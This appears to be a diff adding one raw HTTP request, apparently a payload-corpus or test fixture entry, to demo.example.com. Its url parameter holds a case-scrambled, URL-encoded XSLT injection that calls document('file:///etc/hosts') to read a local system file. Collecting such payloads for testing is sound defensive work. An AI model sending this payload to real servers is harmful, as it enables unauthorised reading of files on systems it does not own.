@@ -1,0 +1,4 @@
+GET /a?url=<xSl:FoR-eAcH%20sElEcT%3D"dOcUmEnT('fIlE:///eTc/HoStS')"> HTTP/1.1
+Host: demo.example.com
+Connection: close
+
